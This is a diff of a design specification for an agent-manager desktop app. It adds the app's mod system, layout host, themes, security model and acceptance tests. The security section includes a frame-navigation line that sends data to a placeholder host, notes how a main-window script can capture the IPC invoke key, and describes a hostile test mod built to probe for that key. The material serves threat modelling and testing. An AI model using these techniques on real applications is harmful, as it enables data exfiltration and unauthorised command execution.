@@ -31,6 +31,8 @@ Not a goal: to replace the agent CLIs. The app is a manager on top of them.
 | D2 | Session mode | The real CLI runs in a pseudo-terminal (PTY). The operator can type in it. |
 | D3 | Autonomy | A permission policy for each role. Risky actions wait for the operator. |
 | D4 | Work folders | One git worktree and one branch for each task. |
+| D5 | Customisation (V1.0, 2026-11-23) | The panels are mods, except the agent CLI container. The layout and the style are customisable. A mod installs with one prompt to an agent. The design is section 11. Its decisions V1 to V19 (section 11.2) were accepted by the operator at gate 1 (2026-11-24, "accept all recommendations" of `.swarm/reports/T-24.md`). |
+| D6 | Authority of a mod (V1.0) | A mod acts as the operator, limited to the capabilities that the operator approved. A mod is not an employee: the hierarchy rules of 4.4 do not apply to it. A mod never changes the permission policy (4.7), an employee file, the settings or the program paths, and never writes into a terminal (11.6). |
 
 ## 3. Terms
 
@@ -486,6 +488,8 @@ A manager does not read the transcript of a report. It gets messages, task notes
 
 ## 5. Screen
 
+This section is the screen of V0. From milestone V1-M1, the screen is a layout that the operator can change (section 11.4). The parts of this section stay, as panels. The exact screens of V1.0 are in `docs/design/v1-layout-mods-theme.md`.
+
 ```
 +-----------+--------------------------------------+-----------+
 |           |  OFFICE of the selected floor        |           |
@@ -522,6 +526,10 @@ The app works with placeholder images when there is no API key.
 | MCP server | `rmcp` crate (official Rust MCP SDK), NOT TRACED fit | Inside the core process |
 | Hook receiver | Local Unix socket or localhost HTTP in the core | Gets status events from CLI hooks |
 | Git | `git` command-line calls | Worktrees and merges |
+| Layout host (V1.0) | A hand-written tree in the UI, with one overlay layer for the content of the leaves. Our JSON is the state | PROBED (P4, section 8): a docking library adds 90 KB gzip and gives no more; a move of a frame node in the DOM reloads the frame |
+| Mod isolation (V1.0) | A sandboxed `<iframe>` from a custom URI scheme, and a broker in the main window | PROBED (P1, section 8). The frame has no Tauri object. One control protects the commands: the invoke key (11.6) |
+| Mod API (V1.0) | One JS object `tower` in the frame, over `postMessage`. Contract: `docs/ipc-mods.md` | The core stays the only authority. No second external protocol next to the MCP server |
+| File watcher (V1.0) | `notify` crate on the user folder | PROBED (P3, section 8): about 100 ms from a save to the event |
 
 Core modules (Rust):
 
@@ -571,6 +579,15 @@ Each milestone ends with an app that a person can use for more than the one befo
 
 Placeholder art is used in M1 to M3. The visual work (M4) can move earlier if the operator wants it.
 
+V0 is closed, except for bug fixes (operator, 2026-11-23). The milestones of V1.0 have the prefix "V1-", so that they are not confused with M1 to M5 above. Their content, acceptance tests and proofs are in section 11.9.
+
+| # | Name | Result |
+|---|---|---|
+| V1-M1 | Layout | The layout host with the built-in panels, the app bar, the edit mode, named layouts, reset. The new default layout, with the agent list and the team activity in the left column |
+| V1-M2 | Themes | The `--tower-*` tokens, theme files, `user.css`, live reload, safe mode |
+| V1-M3 | Mods, read-only | The frame loader, SDK v1 with `floor:read`, `AGENTS.md`, `check`, the watcher for mods, the review dialog, the Mods window |
+| V1-M4 | Mods that act | `tasks:write`, `sessions:control`, `attention:write`, `floor:control`, `net:<host>`. Packages with a layout, mods and a theme |
+
 ## 8. Probe results (gate 1) and open items
 
 | # | Item | Result |
@@ -590,6 +607,17 @@ Placeholder art is used in M1 to M3. The visual work (M4) can move earlier if th
 | N13 | First message as the `[PROMPT]` argument when a startup dialog shows. Codex `check_for_update_on_startup=false` | WORKS, PROBED at step 0 (4.2). Not traced: Codex without `--no-daemon`, and the Codex option "Continue without trusting" hooks |
 | N14 | A Codex agent acts on a message that the Stop hook delivers, when the role instructions explain it | CLOSED on 2026-11-21, PROBED live in the real app: Codex `gpt-6-luna`, low effort, the real role instructions of the app (`team_instructions`). A message row waited while Codex wrote a story. At its `Stop` the app returned the `block` answer with the text "This is not an error. Messages from your team arrived while you worked..." and a `> Please say the word <W> in your next reply.` body. Codex showed "Blocked by hook", kept the same turn, called `tower.send` with the word and then said it, 3 of 3 times (KIWI, LIME, FIG; KIWI in one session, LIME and FIG in a second session). The status stayed `working` through each block. Codex has `stop_hook_active`, so the guards are the same as for Claude. The first gate 1 probe saw Codex call the same text untrusted, with no role instructions. Decision: the Stop hook delivers to Codex too. Evidence: `/tmp/agent-tower-review/gaps/stop-probe/` (`run1/rollout.jsonl`, `run2/rollout.jsonl`, `analyse.py`) |
 | N15 | Nested worktrees: parent `CLAUDE.md` loading, test runners that collect `.swarm/worktrees/` | Changed in M3 (2026-11-21): the session stays in the main checkout, so Claude loads the `CLAUDE.md` of the main checkout as before. A worktree copy of `CLAUDE.md` loading when an employee reads files in the worktree, and test runners that collect `.swarm/worktrees/`: NOT TRACED |
+
+Probes of V1.0 (2026-11-23). The reports are in `.swarm/reports/`. The probe code is not merged.
+
+| # | Item | Result |
+|---|---|---|
+| P1 | A sandboxed frame from a custom URI scheme in the real app on Linux (`T-5.md`) | PROBED in the real binary under Xvfb, WebKitGTK 2.52.6, tauri 2.12.7. A module loads if each response has `Access-Control-Allow-Origin`. The frame has no `__TAURI_INTERNALS__`. `postMessage` works in the two directions; the origin of the frame is opaque. A CSP header blocks `fetch` and `<img>` to a host that is not listed. TWO LIMITS: (1) the frame has the raw IPC channel, and only the invoke key stops a command; with the key, a frame ran a command. An ACL cannot give a frame fewer rights than the window. (2) a CSP does not stop a frame that navigates itself: the data left in the URL |
+| P1b | A control for the navigation of a frame, and a CSP for the main window | NOT TRACED. Defined in 11.10. It must pass before V1-M3. 11.6 says what V1-M3 ships if it fails |
+| P2 | Move a live terminal; drag over a frame (`T-6.md`) | PROBED in Chromium only, on the mock page. A DOM move keeps the xterm instance, the scrollback and the attach; it loses the keyboard focus. A new mount keeps the session but replays at most 256 KB. A drag over a frame stops without a cover layer; pointer capture does not help; a cover layer works. The real app (WebKitGTK): NOT TRACED, see P2b |
+| P2b | The P2 checks in the real app window | NOT TRACED. Defined in 11.10. It must pass before the acceptance of V1-M1 |
+| P3 | A file watcher on the config folder; reload of one frame (`T-7.md`) | PROBED in Rust tests and in Chromium, not in the app. `notify` 8.2: a save gives one event after a debounce of 100 ms for each mod. Events of the kind `Access` must be ignored, or a read makes a reload loop. Only the frame of the changed mod reloads |
+| P4 | `dockview-core` against a hand-written tree (`T-8.md`) | PROBED in Chromium and in WebKitGTK 2.52.6 (MiniBrowser), not in the app window. The hand-written tree with an overlay layer keeps a frame and the terminal alive in 8 of 8 moves, with 0 reloads. Each DOM move of a frame reloads it, in the two engines. A terminal that is hidden with `display: none` resizes to 11 x 7; the overlay layer avoids this |
 
 ## 9. Points closed by the operator (2026-11-19)
 
@@ -615,3 +643,321 @@ Placeholder art is used in M1 to M3. The visual work (M4) can move earlier if th
 6. **Storage.** One Claude transcript was about 600 KB after a few short turns (PROBED). The PTY logs come on top. The logs have a size limit.
 7. **Usage limits.** Each employee uses the subscription limits of its CLI. The gate 1 probes alone used a visible part of the weekly Codex limit.
 8. **Paste into a dialog.** A paste with Enter can approve a permission prompt (PROBED). The rules of 4.5 are the control. A change in those rules needs a new probe.
+9. **One control between a mod and the commands (V1.0).** A mod frame has the raw IPC channel. Only the invoke key of Tauri stops it (PROBED, P1). A script injection in the main window, or host code that gives a Tauri object to a frame, gives a mod each command, `pty_write` included. The rules K1 to K8 and their tests are the control (11.6, 11.9). DECISION (operator, 2026-11-24): this one control is sufficient for V1-M3. A second control (the isolation pattern of Tauri, or a separate webview for mods) must be probed before V1-M4 (probe P7, 11.10).
+10. **A mod that reads can send out (V1.0).** Until probe P1b passes, a mod with `floor:read` can send task text and message previews out of the machine by a navigation of its frame (PROBED, P1). No text of the app can promise the opposite before P1b passes.
+11. **A mod gives work to agents (V1.0).** A mod with `tasks:write` makes tasks that employees act on, with the rights of the employee. The review dialog must say this in plain words.
+12. **A forged approval (V1.0).** An agent with the file rights of the user can edit the approval record. The approval is hard to forge, not impossible to forge.
+13. **Frozen names (V1.0).** Each public mod, layout and theme depends on the names of 11.11. A rename of the product after V1-M2 changes the token prefix, the SDK object and the folder in each of them.
+
+## 11. V1.0: mods, SDK, custom layout, theme, install
+
+Status: written for gate 1 of V1.0 (2026-11-23). Inputs: the reports `T-2.md` (architecture brainstorm), `T-3.md` (UX brainstorm), `T-5.md` to `T-8.md` (probes) in `.swarm/reports/`. The screens and the texts are in `docs/design/v1-layout-mods-theme.md` ("the design note"). The public contract is `docs/ipc-mods.md` ("the contract"). This section holds the decisions, the rules and the proofs. It does not repeat the schemas of the contract.
+
+### 11.1 Name and paths (the one place)
+
+DECISION V1 (operator, 2026-11-24). A rename of the product changes this table, and the placeholder table at the top of the contract. The operator has a new name in mind (candidates: Shellco, Holdco, Skelcrew); it is open.
+
+| What | Value |
+|---|---|
+| Product name on the screen | Agent Tower |
+| Program name | `agent-tower` (`src-tauri/Cargo.toml:2`) |
+| User folder (for a person and an agent) | `~/.config/agent-tower/` (`$XDG_CONFIG_HOME/agent-tower/` when the variable is set) |
+| State folder (for the app only) | `~/.config/dev.agenttower.app/`: the app config folder of Tauri (`src-tauri/src/lib.rs:164`, `src-tauri/tauri.conf.json:5`). It exists today |
+| Install prompt | `Read ~/.config/agent-tower/AGENTS.md, then add this mod: <url>` (also "this layout", "this theme") |
+| URI scheme of a mod frame | `tower-mod` |
+| SDK object | `tower` |
+| Token prefix | `--tower-` |
+
+The last three rows hold a part of the name and freeze at V1-M2 and V1-M3 (11.11). DECISION (operator, 2026-11-24): `tower` is an API word. It stays in the SDK object, the token prefix `--tower-` and the URI scheme `tower-mod` after a rename of the product. So a rename changes only the other rows of this table, and the name does not need to be final before V1-M2.
+
+### 11.2 Decisions
+
+V1 to V13 are **DECISION (operator, 2026-11-24)**: the operator accepted them at gate 1. They are the 13 recommendations that the CEO gave for this spec. The design note has the same 13 as D1 to D13.
+
+| # | Decision |
+|---|---|
+| V1 | The name is "Agent Tower" and the user folder is `~/.config/agent-tower/` (11.1). |
+| V2 | The order is V1-M1 layout, V1-M2 themes, V1-M3 read-only mods, V1-M4 mods that act. There is no layout that is fixed in code before V1-M1. This row is a decision of the operator (2026-11-23), not a default. |
+| V3 | A built-in panel is a compiled Svelte component that follows the panel contract: the same registry, replaceable in a layout. It is not a folder of files that a user edits (11.3). |
+| V4 | A third-party mod runs in a sandboxed frame. It has no shell, no file system and no terminal access in V1.0. There is no "trusted mod" class in V1.0 (11.13). |
+| V5 | A new mod is off until the operator approves its capabilities. A local mod stays on when its files change, if its capabilities do not change (contract, section 3). |
+| V6 | The attention strip is core: a fixed app bar above the layout. |
+| V7 | A structure change of the layout needs the edit mode. Resize always works. |
+| V8 | One global set of named layouts. Not one set for each floor. |
+| V9 | The operator can remove the building panel. The app bar has a floor menu at all times. |
+| V10 | A theme sets `--tower-*` tokens: they are the contract. An optional `user.css` has no guarantee. Safe mode exists. |
+| V11 | The pixel art keeps its night palette, in a scene frame. Art packs come later. |
+| V12 | No pop-out window and no floating panel in V1.0. |
+| V13 | Linux only for V1.0. Each PROBED fact of this section is for Linux with WebKitGTK. |
+
+Decisions of this spec that are not in the list of 13. Each one is **DECISION (operator, 2026-11-24)**: the operator accepted them at gate 1:
+
+| # | Decision | Reason |
+|---|---|---|
+| V14 | Two folders: the user folder for mods, layouts and themes, and the state folder for the approval record, the storage of the mods and the changed copy of a layout. | An agent reads `AGENTS.md` and works in the user folder. The records that give rights are not there. |
+| V15 | The app never changes a layout source. The changes of the operator are a changed copy in the state folder. "Reset" deletes it. "Remove" of an installed layout or theme is an app command (`layout_delete`, `theme_delete`, contract section 9), after a person confirmed. | The same rule for a built-in layout and an installed one. An update of an installed layout does not fight with the edits of the operator. |
+| V16 | `employees:write` is not in V1.0. | An employee file holds its permission policy and its role text. D6: a mod never changes the permission policy. |
+| V17 | A mod cannot send a first message with `sessions.start`, and cannot send a message to an employee. | A text that an agent reads is an order to an agent with a shell. The paste rules of 4.5 are a foundation; a new path needs its own decision. |
+| V18 | The SDK has its own data types. They are not the internal views of the UI. | An internal view changes at each milestone. A public type must not. |
+| V19 | In V1-M1 a built-in panel can read the UI store directly. In V1-M3 the panels `team-activity` and `task-board` (its read path) move to the `tower` interface. | Speed first for V1-M1. The two panels prove the SDK with real use before a third party depends on it. |
+
+### 11.3 What is core and what is a mod
+
+Core, not removable, not a panel:
+- The agent CLI container: the session tabs and the terminal (`Tabs.svelte`, `TerminalArea.svelte`, `TerminalPane.svelte`). It is the leaf `{"core": "terminal"}` of a layout: exactly one, it can move, it cannot be removed.
+- The app bar: the attention strip, the floor menu, the layout menu, "Mods", "Settings" (design note, section 3). Reason, VERIFIED: the strip shows a question and a request of any known floor (`ui/src/lib/components/TopStrip.svelte:5-8`), and the Settings button is in the building column today (`BuildingColumn.svelte:62-80`).
+- The layout host, the broker, the theme engine, the toasts, the modal dialogs, the Mods window, the debug paste bar.
+
+Built-in panels, 8 (agreed with Ines; the ids and sizes are in the contract, 7.3): `office-header`, `agents`, `team-activity`, `building`, `floors`, `office-room`, `hierarchy`, `task-board`.
+
+The panel contract, for a built-in panel and a mod panel:
+- A registry entry: the full id, `title`, `icon`, `min`, `single`, `place`.
+- The layout places it by its id. The operator can add it, move it, remove it and put another panel in its place.
+- An error stays in its slot. A mod panel is a frame. A built-in panel has a Svelte error boundary (the project has Svelte `^5.56.3`, `ui/package.json:31`). NOT TRACED: a boundary catches an error of rendering; an error in an event handler is not tested. The slot shows an error card in the two cases (design note 6.1).
+- A mod panel talks to the app through `tower` only. A built-in panel follows V19.
+
+### 11.4 The layout host
+
+The file format and its rules are in the contract, section 7. The gestures are in the design note, sections 4 and 5.
+
+1. **The tree is the state.** The host draws the tree of the layout file. Each change of the operator is an operation on that tree (move a leaf to one of the drop zones, remove, add, resize, change the active tab, collapse). After each operation the host puts the tree in its normal form (contract 7.2, rules 2 and 3) and saves the changed copy (V15).
+2. **One overlay layer.** The content of each leaf (a built-in panel, a mod frame, the terminal) lives in one flat layer. The tree draws empty slots. The host puts each content box over its slot by position. A change of the tree moves no content node in the DOM (PROBED, P4: `HandTree.svelte` mode `overlay`, 0 reloads in 8 moves in Chromium and WebKitGTK).
+3. **A frame node never moves in the DOM.** A move reloads the frame (PROBED, P4, the two engines).
+4. **The terminal is never mounted again by a layout change.** One `TerminalPane` stays mounted for each session. With the overlay layer its node does not move. If a later design must move it, a DOM move of its wrapper is permitted (PROBED in Chromium, P2: same xterm instance, `session_attach` 1 time) and the host must give the focus back to the terminal after it (P2, finding 1). A new mount is not permitted: it replays at most 256 KB of scrollback and loses the scroll position (P2; `crates/core/src/app/live.rs:52`, cited by `T-6.md`).
+5. **A hidden leaf stays alive.** A leaf of a tab that is not active keeps its last box with `visibility: hidden`. It is not resized and not reloaded (PROBED, P4: with `display: none` a terminal resizes to 11 x 7).
+6. **A cover layer during each drag.** From the pointer-down to the pointer-up of a drag (a panel or a resize handle), a layer covers all content. Without it a frame takes the pointer events and the drag stops (PROBED in Chromium, P2). The host uses pointer events, not the HTML5 drag API (HTML5 drag over a frame is NOT TRACED, P2 finding 8). `ResizeHandle.svelte` uses pointer capture today; over a frame that is not sufficient (P2 finding 7), so it gets the cover layer too.
+7. **Edit mode** is a state of the host (V7). Off: resize, tab clicks and collapse work. On: drag, drop zones, close buttons work, and the content of each panel is inert.
+8. **Sizes.** A size is pixels or a weight. The rules that follow the window today (`ui/src/lib/sizes.ts`, `ui/src/lib/layout.svelte.ts:63-77`) go away. The minimums stay, as the `min` of each panel.
+9. **The app bar is outside the tree.** No layout can hide it.
+
+What goes away, VERIFIED: the fixed grid (`ui/src/routes/+page.svelte:82-104`, `:126`, `:132`), the DOM measure with fixed selectors (`+page.svelte:29-39`), the 5 sizes in `localStorage` (`ui/src/lib/layout.svelte.ts:25`, `:55-61`), the section that joins 6 components (`ui/src/lib/components/Office.svelte:69-88`), the office tab state (`ui/src/lib/store.svelte.ts:196`), which becomes the active tab of a stack.
+
+### 11.5 Themes
+
+The file format, the token list and the rules are in the contract, section 8. The screens are in the design note, section 7.
+
+- A theme file sets `--tower-*` tokens on `:root`. The app reads only these. The theme `night` is the look of today.
+- The work that comes first in V1-M2, VERIFIED: rename the variables of `ui/src/app.css:3-28` and `:184-190`; add tokens for the radius, the border width and the space (today `border-radius: 6px` is a literal, `app.css:74`); remove the colour literals of the components (70 hex literals by the count of T-2); remove the second copy of the status colours in TypeScript (`ui/src/lib/office-layout.ts:22`); build the xterm theme from tokens (`ui/src/lib/terminal.ts:40-62`).
+- A token value with `url(` is refused, because the value goes into the style of the main window.
+- `user.css` is free CSS for the main window. It has no contract. Safe mode does not load it.
+- Safe mode: `agent-tower --safe`, or `Ctrl+Shift+0` in the app. The built-in layout `default` with no changed copy, the theme `night`, no `user.css`, no third-party mod. Safe mode itself deletes and changes nothing; "Remove" in safe mode works as usual. The sessions keep running.
+
+### 11.6 Security
+
+**The risk.** A script in the main window can call each of the 40 commands of the shell (`src-tauri/src/lib.rs:100-141`), with `pty_write` (`:111`), `session_start` (`:107`), `debug_paste` (`:114`) and `floor_permissions_set` (`:137`). It can type into an agent that has a shell, and it can remove the permission policy of 4.7. So a mod must not run in the main window.
+
+**The model.** A mod runs in `<iframe sandbox="allow-scripts">`, from the scheme `tower-mod`, with a CSP header on each response. It talks to a broker in the main window with `postMessage`. The broker checks the approved capabilities and calls the host (contract, sections 5 and 6).
+
+**Fact 1 (PROBED, P1): one control.** The frame has no `__TAURI_INTERNALS__`, but it has the raw channel `window.webkit.messageHandlers.ipc`. A raw message with a wrong key stops in Tauri. A raw message with the invoke key runs the command. Tauri cannot see which frame sent a message, and an ACL applies to the window as a whole. So the rule is:
+
+> The main window never gives the invoke key, a Tauri object, a function or a `MessagePort` to a frame. The broker is the only code that talks to a frame, and it posts plain JSON only.
+
+The rules K1 to K8 that make this checkable are in the contract, 6.4. The tests that prove them are K-1 to K-4 and S-9 to S-13 in 11.9.
+
+Where the key is (VERIFIED in the source of tauri 2.12.7; gate 1 finding 3): a constant in a closure of the init script (`scripts/ipc-protocol.js:12`), sent as the header `Tauri-Invoke-Key` with each `invoke` (`:35`). Tauri injects the script into the main frame only (`src/manager/webview.rs:184`). Results:
+- The key is in no served file. A frame that navigates to `tauri://localhost/` gets a page with no key.
+- A script that runs in the main window can read the key (a wrap of `Headers.prototype.set` or `fetch`; read in the code, not run). So one script injection in the main window equals the key, and rule K4 is the critical rule.
+- Tauri prints the expected key to stderr at each message with a wrong key (`src/webview/mod.rs:2009-2024`). So after a hostile message the log of the app holds the key. That does not give the key to a frame, but no path that a mod can read gets the log (rule K8), and the tests K-1 and S-4 redact the key in their own logs.
+
+**Fact 2 (PROBED, P1): a CSP does not stop a frame that navigates itself.** `location.href = "http://<host>/?data=..."` in a frame with the strict CSP sent the request. The sentence of `T-2.md` section 5, that only the pair `floor:read` + `net:<host>` can send data out, is wrong for a CSP alone.
+
+No control is proven today. The spec chooses these controls, and probe P1b (11.10) must prove them before V1-M3:
+
+| # | Control | State |
+|---|---|---|
+| N1 | The CSP of the main window has `frame-src tower-mod:`. In the CSP standard, `frame-src` applies to each navigation of a child frame. | NOT TRACED in WebKitGTK |
+| N2 | A navigation handler on the Rust side with ONE allow list for the whole webview: `tauri://localhost`, the dev URL (dev builds only), `tower-mod://localhost/`. Each other address is refused, for the main window too. The handler gets the URL only and cannot tell a frame from the main window (VERIFIED: `wry-0.57.3/src/webkitgtk/mod.rs:560-588`, `handler(uri.to_string())`; tauri `on_navigation`, `src/manager/webview.rs:601-625`). The app opens no external link today (VERIFIED: no `window.open`, no opener plugin; the terminal loads only `FitAddon`, `ui/src/lib/terminal.ts:8`). A later external link goes through a system opener, never a navigation. | NOT TRACED: that WebKitGTK raises `NavigationAction` for a navigation of a subframe |
+| N3 | The `sandbox` attribute has `allow-scripts` only: no form submit, no pop-up, no top navigation, no download. The mod CSP has `form-action 'none'`, `base-uri 'none'`, `frame-src 'none'`. | The sandbox flags are standard. NOT TRACED here |
+| N4 | The host counts the `load` events of each frame. A load that the host did not start stops the broker for that frame and removes it (contract 6.1). | Design. It limits what a frame gets after a navigation. It does not stop the first request |
+
+P1b passes only when N1 or N2 stops each navigation item of the test list AND no other item of the list reaches the listener. An item that the check cannot see (for example a DNS query) counts as "reaches the listener".
+
+**What V1-M3 ships if P1b fails.** V1-M3 ships. Its mods are read-only, so the damage is that floor data leaves the machine. The trust text changes, not the architecture:
+- `floor:read` has the level 3 "high" in the review dialog.
+- The dialog says for `floor:read`: the mod can read the floor and can send it out of this computer.
+- No text of the app says that a mod cannot use the network.
+- N3 and N4 stay.
+- V1-M4 (`net:<host>` as a separate, weaker-or-equal right) is then decided again at its own gate.
+
+If P1b passes (each item of step 3 clean, as above), the dialog can say "This mod cannot use the network." for a mod with no `net:` capability. A pass for the navigations only is not sufficient: then the build uses the fallback texts above.
+
+**The CSP of the main window.** Today it is `null` (`src-tauri/tauri.conf.json:21`). V1-M3 needs one for N1, and rule K4 is weaker without one. The candidate:
+
+```
+default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:;
+font-src 'self' data:; connect-src 'self' ipc: http://ipc.localhost; frame-src tower-mod:;
+object-src 'none'; base-uri 'none'
+```
+
+NOT TRACED: that the app works with it (the inline styles of Svelte, the logo images, the IPC of Tauri, the dev server on `http://localhost:1420`). It is a part of P1b. It also limits what `user.css` and a theme can load.
+
+**Approval.** The rules are in the contract, section 3. The broker uses the approved list, never the list of the manifest. The scheme handler serves the files of a mod only when the mod is enabled and the hash of its folder is the approved hash.
+
+**Limits that stay, stated plainly:**
+- The sandbox protects against the code of a mod at run time. It does not protect against the agent that installs the mod. That agent has the file rights of the user and can edit the approval record. This is the trust that the operator gives an agent with a shell today.
+- "Local mod" means "no `source` field". A mod says this itself. It sets only the first value of the switch `keep_on`, which the operator sees in the review dialog.
+- A floor employee can install a mod if its permission mode lets it write in the user folder. NOT TRACED: which permission modes of 4.7 allow that write. The review in the app is the control.
+- `tasks:write` lets a mod give work to an employee (risk 11 of section 10). So it has the level 3 "high" in the review dialog (gate 1 finding 10; DECISION (operator, 2026-11-24)).
+
+### 11.7 Install and the watcher
+
+- The app writes `AGENTS.md`, `tower.d.ts`, `tokens.css` and `builtin/` into the user folder at each start (contract, sections 1 and 10).
+- An agent copies files into `mods/`, `layouts/` or `themes/` and runs `agent-tower check <path>` (contract, section 11). The app never downloads.
+- The watcher sees the change in about 100 ms and sends `mods-changed` (contract, section 9; PROBED, P3). The UI shows a toast. A new mod is off (V5).
+- "Remove" in the app deletes the mod folder, its record and its storage, after a person confirmed. "Remove" of a layout or a theme deletes its file (`layout_delete`, `theme_delete`). "Update" copies a prompt for an agent.
+- `check` needs argument handling that the binary does not have today (`src-tauri/src/main.rs:4-6`). It runs before the single-instance lock (`src-tauri/src/lib.rs:166-171`), so it works while the app runs.
+- No registry and no gallery in V1.0.
+
+### 11.8 What changes in the code
+
+| Where (VERIFIED) | Change | Milestone |
+|---|---|---|
+| `ui/src/routes/+page.svelte:82-104` | The fixed grid becomes the app bar and the layout host | V1-M1 |
+| `+page.svelte:29-39`, `ui/src/lib/layout.svelte.ts`, `ui/src/lib/sizes.ts` | The sizes move to the layout file. The minimums become panel `min` values | V1-M1 |
+| `ui/src/lib/components/Office.svelte:69-88`, `BuildingColumn.svelte` | Split into the 8 panels. `TopStrip` and the Settings button move to the app bar | V1-M1 |
+| `ui/src/lib/components/TerminalArea.svelte`, `TerminalPane.svelte`, `Toasts.svelte` | The terminal lives in the overlay layer. The toasts follow the box of the terminal leaf (`Toasts.svelte:2-5` anchors them to the terminal area) | V1-M1 |
+| `src-tauri/src/lib.rs:100-141` | The new commands and the event of the contract, section 9 | V1-M1 to V1-M3 |
+| `src-tauri/src/main.rs:4-6`, `lib.rs:164-171` | Arguments: `check`, `--safe`. The user folder | V1-M2 (`--safe`), V1-M3 (`check`) |
+| `ui/src/app.css`, the components, `office-layout.ts:22`, `terminal.ts:40-62` | Tokens (11.5) | V1-M2 |
+| A new core module next to `crates/core/src/app/floors_watch.rs` | The watcher, the validation, the approval record, the storage | V1-M1 (layouts), V1-M2 (themes), V1-M3 (mods) |
+| `src-tauri/tauri.conf.json:21` | A CSP for the main window | V1-M3 (after P1b) |
+| `ui/src/lib/ipc.ts:42-48`, `:71-76`, `ui/src/lib/mock.ts` | The mock backend gets the new commands, so the mock page and the e2e tests have layouts, themes and mods | each milestone |
+| `ui/src/lib/store.svelte.ts` | The broker reads it through one facade (contract 5.3) | V1-M3 |
+
+Contracts: `docs/ipc-mods.md` is new. The contracts that exist do not change. `senior-engineer` completes the JSON shapes of its section 9.
+
+### 11.9 Milestones: acceptance and proofs
+
+The acceptance test of each milestone is the list of actions of a person in the design note, section 10. All of them run at 1280 x 800, on Linux, in the real app. This section gives the tests that prove each milestone, and for each test the broken build on which it must go red. A test that cannot go red on its broken build is not accepted.
+
+A test that reuses the code of a probe (the P1 harness of T-5, the watcher tests of T-7) copies it into the product tests. The probe branches do not go to `main`.
+
+Test levels: "unit" = `vitest` in `ui/` or `cargo test`; "mock e2e" = the mock page in Chromium (`ui/package.json`, script `e2e`); "app" = the real binary under Xvfb, as `probes/p1/run.sh` of P1 did; "hand" = a person in the real window, with a written checklist (the product tester).
+
+**V1-M1, layout.** Acceptance: design note 10, M1, steps 1 to 21.
+
+| Test | Level | Proves | Must go red on |
+|---|---|---|---|
+| L-1 | unit | The layout validation: the rules of the contract 7.2, one case for each rule | A validator that accepts a file with no terminal leaf, or with two |
+| L-2 | unit, with random operation lists | After each list of move, remove, add, resize: the tree is valid and in normal form, and has exactly one terminal | An operation "remove" that can remove the terminal; a move that leaves a `row` in a `row` |
+| L-3 | unit | Sizes: pixels, weights, `min`, the collapse order of a small window (design note 4.5) | A resolver that gives the terminal less than its minimum at 900 px |
+| L-4 | unit (Rust) | `layout_save` writes the changed copy in the state folder; the source file has the same bytes after it; `layout_reset` deletes the copy | A `layout_save` that writes into the user folder |
+| L-5 | mock e2e | A switch of the layout and 3 moves in the edit mode with a live session: `session_attach` was called 1 time in total, and the xterm instance is the same (the counters of P2) | A host that mounts `TerminalPane` again |
+| L-6 | mock e2e | With a test frame as a leaf: 0 new `load` events of the frame after 8 moves and a tab switch (the counters of P4) | A host that puts the content in the slot (the mode `reparent` of P4) |
+| L-7 | mock e2e | A drag that ends over a test frame: the page gets the pointer-up and the leaf lands (the counters of P2) | A build with no cover layer |
+| L-8 | mock e2e | In the layouts `default` and `focus`, and in a layout with no building, a question of another floor turns the app bar amber | An app bar that is a panel of the layout |
+| L-9 | mock e2e | The first start shows the default layout: the left column has `office-header`, `agents`, `team-activity`, `building` from the top | A default layout file with another order |
+| L-10 | hand, in the app (P2b) | The checks of P2b (11.10) | — (a checklist; it is the WebKitGTK proof that P2 does not give) |
+
+**V1-M2, themes.** Acceptance: design note 10, M2, steps 1 to 9.
+
+| Test | Level | Proves | Must go red on |
+|---|---|---|---|
+| T-1 | unit | The theme reader: only `--tower-*` of `:root`; a value with `url(`, `URL(`, `Url(`, `image-set(`, `{`, `}`, `;` or `<` is refused; an unknown token is ignored; the count of lines that cannot be read; the host sets values with `setProperty` only | A reader that passes `URL(http://x)` or `red} #s{...}` to the page |
+| T-2 | unit | Each token of the contract 8.3 has a default; the generated `tokens.css` is equal to the list | A token that is added to the code and not to the list, or removed from the list |
+| T-3 | unit, a scan of the source | No colour literal (3, 4, 6 or 8 hex digits) in a component, except a list of allowed files (the scene art) | A new `#fff` in a component |
+| T-4 | unit | The xterm theme is built from the `--tower-term-*` tokens | A terminal that keeps the constant of today |
+| T-5 | unit | The contrast function gives the 3 warnings of the design note 7.4 at the limits | A function that never warns |
+| T-6 | unit (Rust) | The watcher: a read gives no event (the case of the P3 test `c_a_read_gives_no_event`, copied into the product tests: the probe branch does not go to `main`); a save by temp file and rename gives 1 event; with a window of 0 ms the same save gives more (the control of P3) | A watcher with no `Access` filter; a watcher with no debounce |
+| T-7 | mock e2e | With a `user.css` that hides the layout host, `Ctrl+Shift+0` gives a usable app with the safe-mode bar; the session count does not change | A safe mode that loads `user.css` |
+| T-8 | unit (Rust) | `--safe`: `ui_state_get` gives `safe: true`, `user_css_get` gives null, and no stored setting changes | A safe mode that writes the settings |
+
+**V1-M3, mods that read.** Acceptance: design note 10, M3, steps 1 to 11. P1b must have a result before this milestone starts.
+
+| Test | Level | Proves | Must go red on |
+|---|---|---|---|
+| K-1 | app | A hostile test mod collects each string that it gets (`init`, each `result` value and error, each `event` payload, the text of `/@tower/v1/sdk.js` and `tower.css`, its own files). It tries each string of 16 characters or more as the key on `window.webkit.messageHandlers.ipc`, and calls each SDK method. No command with the marker of the test reaches a handler. The second run, "leak": a test build puts the key into a BROKER answer (the `message` of an error), and then the command MUST reach the handler. The test redacts the key in its logs | The run "leak" is the broken build: there the first assertion must fail. A K-1 that passes in the run "leak" is a broken test |
+| K-2 | unit, at the broker level | The broker with a fake frame window that records each `postMessage`. The test calls each method and each topic of the contract 5.3. Each posted value deep-equals its plain copy, and no string starts with `__CHANNEL__:`. Also: `plain()` throws for a function, a Tauri `Channel` (it has `toJSON`), a `MessagePort`, `window`, an `Error`, a `BigInt` | A broker that posts its input object as it is; a `plain()` that converts in place of a refusal |
+| K-3 | unit, a scan of the source with no comments and no test files | `__TAURI`, `@tauri-apps/api` and `@tauri-apps/plugin-` are in `ui/src/lib/ipc.ts` and `ui/src/lib/browse.ts` only (the dialog plugin, `browse.ts:64`); `postMessage` to a frame window is in the broker module only; no `{@html}` and no `innerHTML` takes a mod string | An import of `@tauri-apps/api` in the broker; a toast that renders a mod string as HTML |
+| K-4 | unit | Each method of the table of the contract 5.3 whose row names a capability, called with no capability, gives `no_capability` with the fixed text of rule K7; each "default" method works with no capability. The test reads the table: a method with no row, or a row with no test, fails | A new method that is added with no capability |
